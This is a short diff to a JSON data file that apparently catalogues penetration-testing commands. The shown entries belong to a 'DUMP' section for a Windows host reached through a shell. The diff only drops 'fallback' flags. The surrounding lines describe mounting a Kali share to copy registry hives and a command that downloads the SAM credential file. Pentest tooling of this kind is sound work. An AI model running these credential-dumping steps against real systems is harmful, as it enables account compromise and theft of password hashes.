@@ -20379,7 +20379,6 @@
     "section": "DUMP",
     "route": "A shell on the box",
     "shell": "cmd",
-    "fallback": true,
     "env": "kali"
    },
    {
@@ -20409,8 +20408,7 @@
     "explanation": "On the box: mount the Kali share and copy the hives. && so each step fails fast - stops at the first copy that can't reach the share",
     "section": "DUMP",
     "route": "A shell on the box",
-    "shell": "cmd",
-    "fallback": true
+    "shell": "cmd"
    },
    {
     "cmd": "download C:/Users/<USER>/AppData/Local/Temp/sam",
